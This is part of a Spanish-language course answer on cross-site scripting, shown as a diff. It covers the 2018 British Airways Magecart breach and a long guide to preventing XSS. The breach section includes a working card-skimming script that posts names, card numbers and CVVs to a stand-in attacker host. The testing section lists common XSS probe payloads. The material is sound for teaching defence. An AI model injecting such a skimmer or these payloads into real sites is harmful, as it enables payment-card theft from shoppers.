+ATAQUE 3: BRITISH AIRWAYS DATA BREACH - 2018
+================================================================================
+
+CONTEXTO:
+British Airways, una de las aerolíneas más grandes del mundo.
+
+EL ATAQUE:
+- Septiembre 2018
+- 380,000 transacciones de pago comprometidas
+- Ataque sofisticado usando XSS + MageCart
+
+TÉCNICA - MAGECART:
+MageCart es un grupo de cibercriminales que usa XSS para robar datos de tarjetas:
+
+Paso 1 - Compromiso inicial:
+- Atacantes encontraron vulnerabilidad XSS en el sitio de BA
+- O comprometieron un proveedor tercero (supply chain attack)
+
+Paso 2 - Inyección de skimmer:
+```javascript
+<script src="https://ba-payment-secure.com/payment.js"></script>
+```
+
+El dominio parecía legítimo (ba-payment-secure.com) pero era del atacante.
+
+Paso 3 - Skimming de datos:
+```javascript
+// payment.js malicioso
+document.querySelector('form').addEventListener('submit', function(e) {
+  var cardData = {
+    nombre: document.querySelector('#name').value,
+    numero: document.querySelector('#cardnumber').value,
+    cvv: document.querySelector('#cvv').value,
+    expiry: document.querySelector('#expiry').value
+  };
+
+  // Enviar a servidor del atacante
+  fetch('https://attacker-server.com/collect', {
+    method: 'POST',
+    body: JSON.stringify(cardData)
+  });
+
+  // Dejar que el formulario se envíe normalmente
+  // (usuario no sospecha nada)
+});
+```
+
+DATOS ROBADOS:
+- Nombres completos
+- Números de tarjetas de crédito
+- CVV
+- Fechas de expiración
+- Direcciones de facturación
+- Período: 21 de agosto - 5 de septiembre de 2018
+
+DETECCIÓN:
+- Un investigador de seguridad notó el script sospechoso
+- British Airways fue notificada
+- Tuvieron que apagar el sitio para investigación forense
+
+CONSECUENCIAS:
+
+FINANCIERAS:
+- Multa de £20 millones por ICO (Information Commissioner's Office) UK
+  - Originalmente iba a ser £183 millones (máximo bajo GDPR)
+  - Reducida por impacto de COVID en la industria
+- Múltiples demandas colectivas
+- Costos de remediación y monitoreo de crédito
+
+REPUTACIONALES:
+- Pérdida de confianza de clientes
+- Cobertura mediática negativa global
+- Daño a marca premium de BA
+
+TÉCNICAS:
+- Uso de dominio look-alike (typosquatting)
+- Código ofuscado para evadir detección
+- Timing attack (solo activo durante horas de compra)
+- Ataque precisamente dirigido (solo páginas de pago)
+
+PREVENCIÓN (lo que falló):
+✗ No usaban Content Security Policy (CSP)
+✗ No monitoreaban scripts de terceros
+✗ No usaban Subresource Integrity (SRI)
+✗ Sanitización inadecuada de inputs
+
+PREVENCIÓN (lo que deberían haber hecho):
+✓ Implementar CSP estricto
+✓ SRI para todos los scripts externos
+✓ Monitoreo continuo de cambios en código
+✓ Análisis regular de vulnerabilidades
+✓ Segmentación de datos sensibles
+✓ Tokenización de tarjetas
+
+CÓDIGO DEFENSIVO:
+```html
+<!-- CSP Header -->
+Content-Security-Policy:
+  script-src 'self' https://trusted-cdn.com;
+  connect-src 'self';
+
+<!-- Subresource Integrity -->
+<script
+  src="https://trusted-cdn.com/library.js"
+  integrity="sha384-oqVuAfXRKap7fdgcCY5uykM6+R9GqQ8K/uxy9rx7HNQlGYl1kPzQho1wx4JwY8wC"
+  crossorigin="anonymous">
+</script>
+```
+
+LECCIONES CLAVE:
+1. XSS puede tener consecuencias financieras masivas
+2. Ataques de supply chain son vectores serios
+3. Conformidad con regulaciones (GDPR, PCI-DSS) es crítica
+4. Defense-in-depth: múltiples capas de seguridad
+5. Monitoreo continuo es esencial
+
+
+COMPARACIÓN DE LOS TRES ATAQUES:
+================================================================================
+
+┌──────────────┬─────────────┬─────────────┬──────────────────┐
+│              │ Samy Worm   │ Twitter XSS │ British Airways  │
+├──────────────┼─────────────┼─────────────┼──────────────────┤
+│ Año          │ 2005        │ 2010        │ 2018             │
+├──────────────┼─────────────┼─────────────┼──────────────────┤
+│ Tipo XSS     │ Stored      │ Reflected   │ Stored (3rd      │
+│              │             │             │ party)           │
+├──────────────┼─────────────┼─────────────┼──────────────────┤
+│ Objetivo     │ Fama        │ Spam/Malware│ Robo financiero  │
+├──────────────┼─────────────┼─────────────┼──────────────────┤
+│ Víctimas     │ 1M+ usuarios│ Miles       │ 380K             │
+│              │             │             │ transacciones    │
+├──────────────┼─────────────┼─────────────┼──────────────────┤
+│ Sofisticación│ Alta        │ Media       │ Muy Alta         │
+├──────────────┼─────────────┼─────────────┼──────────────────┤
+│ Daño         │ Reputacional│ Reputacional│ Financiero       │
+│              │             │ + Spam      │ masivo           │
+├──────────────┼─────────────┼─────────────┼──────────────────┤
+│ Multas/Costos│ Minimal     │ Ninguna     │ £20M+ en multas  │
+└──────────────┴─────────────┴─────────────┴──────────────────┘
+
+CONCLUSIÓN:
+Estos tres ataques muestran la evolución de XSS:
+- 2005: Demostración de concepto (prueba de viabilidad)
+- 2010: Propagación masiva (impacto en marca)
+- 2018: Crimen organizado (lucro financiero)
+
+La sofisticación y el impacto financiero han aumentado dramáticamente.
+
+
+================================================================================
+PREGUNTA 10: Menciona qué métodos preventivos existen y cómo se implementan
+================================================================================
+
+RESPUESTA:
+
+MÉTODOS PREVENTIVOS CONTRA XSS - GUÍA COMPLETA
+
+1. SANITIZACIÓN Y ESCAPADO DE OUTPUT
+================================================================================
+
+A) PHP - htmlspecialchars():
+```php
+<?php
+// SIEMPRE escapar antes de mostrar
+$user_input = $_GET['search'];
+$safe_output = htmlspecialchars($user_input, ENT_QUOTES, 'UTF-8');
+echo "Búsqueda: " . $safe_output;
+
+// Para HTML attributes
+echo '<input value="' . htmlspecialchars($value, ENT_QUOTES, 'UTF-8') . '">';
+
+// Para JavaScript context (más estricto)
+$json_safe = json_encode($value, JSON_HEX_TAG | JSON_HEX_AMP | JSON_HEX_APOS | JSON_HEX_QUOT);
+echo "<script>var data = $json_safe;</script>";
+?>
+```
+
+Convierte:
+- `<` → `&lt;`
+- `>` → `&gt;`
+- `"` → `&quot;`
+- `'` → `&#039;`
+- `&` → `&amp;`
+
+B) JavaScript - Escapado manual:
+```javascript
+function escapeHTML(str) {
+  return str
+    .replace(/&/g, '&amp;')
+    .replace(/</g, '&lt;')
+    .replace(/>/g, '&gt;')
+    .replace(/"/g, '&quot;')
+    .replace(/'/g, '&#x27;')
+    .replace(/\//g, '&#x2F;');
+}
+
+// Usar con textContent (nunca innerHTML)
+element.textContent = userInput;  // ✓ SEGURO
+element.innerHTML = userInput;    // ✗ PELIGROSO
+```
+
+C) Python (Jinja2):
+```python
+from jinja2 import Template, escape
+
+# Jinja2 auto-escapa por defecto
+template = Template('<p>Hola {{ name }}</p>')
+output = template.render(name=user_input)  # Automáticamente escapado
+
+# Manual
+safe_text = escape(user_input)
+```
+
+D) Contextos diferentes requieren escapado diferente:
+```html
+<!-- HTML Content -->
+<div>{{ html_escape(data) }}</div>
+
+<!-- HTML Attribute -->
+<input value="{{ attr_escape(data) }}">
+
+<!-- JavaScript -->
+<script>
+  var data = {{ js_escape(data) }};
+</script>
+
+<!-- CSS -->
+<style>
+  .class { color: {{ css_escape(data) }}; }
+</style>
+
+<!-- URL -->
+<a href="/search?q={{ url_escape(data) }}">
+```
+
+
+2. CONTENT SECURITY POLICY (CSP)
+================================================================================
+
+CSP es un header HTTP que controla qué recursos puede cargar/ejecutar la página.
+
+A) IMPLEMENTACIÓN BÁSICA:
+```php
+<?php
+// En PHP
+header("Content-Security-Policy: default-src 'self'; script-src 'self'; object-src 'none';");
+?>
+```
+
+```html
+<!-- O como meta tag -->
+<meta http-equiv="Content-Security-Policy"
+      content="default-src 'self'; script-src 'self'; object-src 'none';">
+```
+
+B) CONFIGURACIÓN AVANZADA:
+```
+Content-Security-Policy:
+  default-src 'self';
+  script-src 'self' https://trusted-cdn.com;
+  style-src 'self' 'unsafe-inline';
+  img-src 'self' data: https:;
+  font-src 'self' https://fonts.gstatic.com;
+  connect-src 'self' https://api.example.com;
+  frame-ancestors 'none';
+  base-uri 'self';
+  form-action 'self';
+  upgrade-insecure-requests;
+  block-all-mixed-content;
+```
+
+C) DIRECTIVAS CLAVE:
+- `default-src`: Fallback para otros recursos
+- `script-src`: De dónde se pueden cargar scripts
+- `style-src`: Hojas de estilo
+- `img-src`: Imágenes
+- `connect-src`: AJAX, WebSockets
+- `frame-ancestors`: Quién puede framear la página (anti-clickjacking)
+- `form-action`: A dónde pueden enviar formularios
+
+D) VALORES IMPORTANTES:
+- `'self'`: Solo del mismo origen
+- `'none'`: No permitir nada
+- `'unsafe-inline'`: Permite inline scripts (EVITAR SI POSIBLE)
+- `'unsafe-eval'`: Permite eval() (EVITAR)
+- `'nonce-xxx'`: Solo scripts con nonce específico
+- `'strict-dynamic'`: Propaga trust a scripts cargados dinámicamente
+
+E) USO DE NONCES (recomendado):
+```php
+<?php
+// Generar nonce aleatorio
+$nonce = base64_encode(random_bytes(16));
+
+// Header CSP
+header("Content-Security-Policy: script-src 'nonce-$nonce' 'strict-dynamic';");
+?>
+
+<script nonce="<?php echo $nonce; ?>">
+  // Solo este script se ejecutará
+  console.log('Script legítimo');
+</script>
+```
+
+F) MODO REPORT-ONLY (para testing):
+```
+Content-Security-Policy-Report-Only:
+  default-src 'self';
+  report-uri /csp-violation-report;
+```
+
+G) SUBRESOURCE INTEGRITY (SRI):
+Combinado con CSP para verificar integridad de recursos externos:
+```html
+<script
+  src="https://cdn.example.com/library.js"
+  integrity="sha384-oqVuAfXRKap7fdgcCY5uykM6+R9GqQ8K/uxy9rx7HNQlGYl1kPzQho1wx4JwY8wC"
+  crossorigin="anonymous">
+</script>
+```
+
+
+3. VALIDACIÓN DE INPUT
+================================================================================
+
+A) VALIDACIÓN DE TIPO:
+```php
+<?php
+// Validar que sea número
+$id = $_GET['id'];
+if (!is_numeric($id)) {
+  die('ID inválido');
+}
+
+// Validar email
+$email = $_POST['email'];
+if (!filter_var($email, FILTER_VALIDATE_EMAIL)) {
+  die('Email inválido');
+}
+
+// Validar URL
+$url = $_POST['url'];
+if (!filter_var($url, FILTER_VALIDATE_URL)) {
+  die('URL inválida');
+}
+?>
+```
+
+B) WHITELIST (lista blanca):
+```php
+<?php
+// Solo permitir valores específicos
+$allowed_colors = ['red', 'blue', 'green'];
+$color = $_GET['color'];
+
+if (!in_array($color, $allowed_colors, true)) {
+  $color = 'red';  // Valor por defecto
+}
+?>
+```
+
+C) LIMITACIÓN DE LONGITUD:
+```php
+<?php
+$username = $_POST['username'];
+
+// Validar longitud
+if (strlen($username) > 50) {
+  die('Username demasiado largo');
+}
+
+// Limitar caracteres
+if (!preg_match('/^[a-zA-Z0-9_-]+$/', $username)) {
+  die('Username contiene caracteres inválidos');
+}
+?>
+```
+
+D) VALIDACIÓN CON REGEX:
+```php
+<?php
+// Solo alfanuméricos y espacios
+if (!preg_match('/^[a-zA-Z0-9\s]+$/', $input)) {
+  die('Input inválido');
+}
+
+// Validar formato específico
+if (!preg_match('/^\d{4}-\d{2}-\d{2}$/', $date)) {
+  die('Formato de fecha inválido');
+}
+?>
+```
+
+
+4. HTTPONLY Y SECURE FLAGS EN COOKIES
+================================================================================
+
+```php
+<?php
+// Configuración segura de cookies
+setcookie('session_id', $session_id, [
+  'expires' => time() + 3600,
+  'path' => '/',
+  'domain' => '.example.com',
+  'secure' => true,      // Solo HTTPS
+  'httponly' => true,    // No accesible desde JavaScript (previene XSS)
+  'samesite' => 'Strict' // Previene CSRF
+]);
+
+// En session PHP
+ini_set('session.cookie_httponly', 1);
+ini_set('session.cookie_secure', 1);
+ini_set('session.cookie_samesite', 'Strict');
+?>
+```
+
+Impacto:
+- `httponly`: Aunque haya XSS, no se puede robar cookie con `document.cookie`
+- `secure`: Cookie solo se envía por HTTPS
+- `samesite`: Cookie no se envía en requests cross-site
+
+
+5. PREPARED STATEMENTS (previene SQL injection que puede llevar a XSS)
+================================================================================
+
+```php
+<?php
+// VULNERABLE
+$username = $_POST['username'];
+$query = "SELECT * FROM users WHERE username = '$username'";  // ❌
+
+// SEGURO - Prepared Statement
+$stmt = $pdo->prepare("SELECT * FROM users WHERE username = :username");
+$stmt->execute(['username' => $username]);  // ✓
+
+// MySQLi
+$stmt = $mysqli->prepare("SELECT * FROM users WHERE username = ?");
+$stmt->bind_param("s", $username);
+$stmt->execute();
+?>
+```
+
+
+6. FRAMEWORKS Y LIBRERÍAS CON AUTO-ESCAPADO
+================================================================================
+
+A) React:
+```javascript
+// React auto-escapa por defecto
+function Component() {
+  return <div>{userInput}</div>;  // ✓ SEGURO
+}
+
+// Peligroso
+function Component() {
+  return <div dangerouslySetInnerHTML={{__html: userInput}} />;  // ❌
+}
+```
+
+B) Vue.js:
+```vue
+<!-- Auto-escapado -->
+<div>{{ userInput }}</div>  <!-- ✓ SEGURO -->
+
+<!-- Peligroso -->
+<div v-html="userInput"></div>  <!-- ❌ -->
+```
+
+C) Angular:
+```typescript
+// DomSanitizer para casos específicos
+import { DomSanitizer } from '@angular/platform-browser';
+
+constructor(private sanitizer: DomSanitizer) {}
+
+getSafeHtml(html: string) {
+  return this.sanitizer.sanitize(SecurityContext.HTML, html);
+}
+```
+
+
+7. BIBLIOTECAS DE SANITIZACIÓN
+================================================================================
+
+A) DOMPurify (JavaScript):
+```javascript
+// Limpiar HTML peligroso
+import DOMPurify from 'dompurify';
+
+const dirty = '<script>alert("XSS")</script><p>Texto seguro</p>';
+const clean = DOMPurify.sanitize(dirty);
+// Resultado: '<p>Texto seguro</p>'
+
+// Con opciones
+const clean = DOMPurify.sanitize(dirty, {
+  ALLOWED_TAGS: ['p', 'br', 'strong', 'em'],
+  ALLOWED_ATTR: ['class']
+});
+```
+
+B) HTML Purifier (PHP):
+```php
+<?php
+require_once 'htmlpurifier/HTMLPurifier.auto.php';
+
+$config = HTMLPurifier_Config::createDefault();
+$purifier = new HTMLPurifier($config);
+
+$dirty_html = $_POST['content'];
+$clean_html = $purifier->purify($dirty_html);
+?>
+```
+
+C) Bleach (Python):
+```python
+import bleach
+
+dirty_html = '<script>alert("XSS")</script><p>Texto</p>'
+clean_html = bleach.clean(
+    dirty_html,
+    tags=['p', 'br', 'strong', 'em'],
+    attributes={'a': ['href', 'title']},
+    strip=True
+)
+```
+
+
+8. X-XSS-PROTECTION HEADER (legacy)
+================================================================================
+
+```php
+<?php
+// Activa filtro XSS del navegador (navegadores antiguos)
+header('X-XSS-Protection: 1; mode=block');
+
+// Nota: Deprecado en navegadores modernos
+// CSP es la solución moderna
+?>
+```
+
+
+9. WAF (Web Application Firewall)
+================================================================================
+
+Servicios como:
+- Cloudflare
+- AWS WAF
+- ModSecurity
+
+Detectan y bloquean patrones de ataque XSS.
+
+Ejemplo de regla ModSecurity:
+```
+SecRule ARGS "@rx <script" "id:1,deny,status:403,msg:'XSS Attack Detected'"
+```
+
+
+10. AUDITORÍAS Y TESTING
+================================================================================
+
+A) HERRAMIENTAS AUTOMÁTICAS:
+- OWASP ZAP
+- Burp Suite
+- Acunetix
+- Netsparker
+
+B) TESTING MANUAL:
+Payloads de prueba:
+```
+<script>alert('XSS')</script>
+<img src=x onerror=alert('XSS')>
+<svg onload=alert('XSS')>
+<iframe src=javascript:alert('XSS')>
+<body onload=alert('XSS')>
+<input onfocus=alert('XSS') autofocus>
+<select onfocus=alert('XSS') autofocus>
+<textarea onfocus=alert('XSS') autofocus>
+<marquee onstart=alert('XSS')>
+```
+
+C) CODE REVIEW:
+Buscar patrones peligrosos:
+```php
+// Búsqueda en código
+grep -r "echo.*\$_GET" .
+grep -r "echo.*\$_POST" .
+grep -r "innerHTML.*=" .
+grep -r "eval\(" .
+```
+
+
+RESUMEN - IMPLEMENTACIÓN POR CAPAS
+================================================================================
+
+CAPA 1 - INPUT:
+✓ Validar tipo de datos
+✓ Limitar longitud
+✓ Whitelist de caracteres permitidos
+
+CAPA 2 - PROCESAMIENTO:
+✓ Usar prepared statements
+✓ Sanitizar si es necesario (HTML Purifier, DOMPurify)
+
+CAPA 3 - STORAGE:
+✓ Almacenar datos raw (sin procesar)
+✓ Escapar solo al mostrar
+
+CAPA 4 - OUTPUT:
+✓ htmlspecialchars() / equivalente
+✓ Escapado contextual (HTML, JS, CSS, URL)
+✓ Usar textContent en vez de innerHTML
+
+CAPA 5 - HEADERS:
+✓ Content-Security-Policy
+✓ X-Content-Type-Options: nosniff
+✓ X-Frame-Options: DENY
+✓ HttpOnly y Secure cookies
+
+CAPA 6 - MONITOREO:
+✓ WAF
+✓ CSP report-uri
+✓ Auditorías regulares
+✓ Bug bounty program
+
+
+CHECKLIST FINAL
+================================================================================
+□ Todo output usa htmlspecialchars() o equivalente
+□ CSP implementado y testeado
+□ Cookies con HttpOnly y Secure
+□ Validación de input en todo formulario
+□ Prepared statements para SQL
+□ SameSite cookies para prevenir CSRF
+□ SRI para scripts externos
+□ Framework con auto-escapado
+□ Testing regular con herramientas
+□ Code review enfocado en seguridad
+□ Educación continua del equipo de desarrollo
+
+================================================================================
+FIN DE RESPUESTAS A PREGUNTAS
+================================================================================
